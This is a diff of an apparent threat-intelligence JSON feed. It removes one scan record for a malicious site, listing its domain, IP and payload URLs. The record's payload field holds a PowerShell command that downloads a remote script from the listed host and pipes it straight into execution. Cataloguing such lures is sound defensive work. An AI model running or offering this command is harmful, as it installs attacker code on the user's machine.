@@ -6776,24 +6776,5 @@
     ],
     "ReportId": "cmx2ildup0jfe0omlyunrstiu",
     "ScannedAt": "2026-11-30T00:13:10.155000+00:00"
-  },
-  {
-    "UrlDomain": "www.shahajada-al-mursalin.rf.gd",
-    "DeliveryUrl": [
-      "cosmical2049.com"
-    ],
-    "PayloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "IP": [
-      "185.27.134.144"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
-    "ResolvedDownloadUrl": [
-      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
-    ],
-    "ReportId": "cmx2eozr80fsg0oml23nt8ndg",
-    "ScannedAt": "2026-11-29T22:24:00.070000+00:00"
   }
 ]
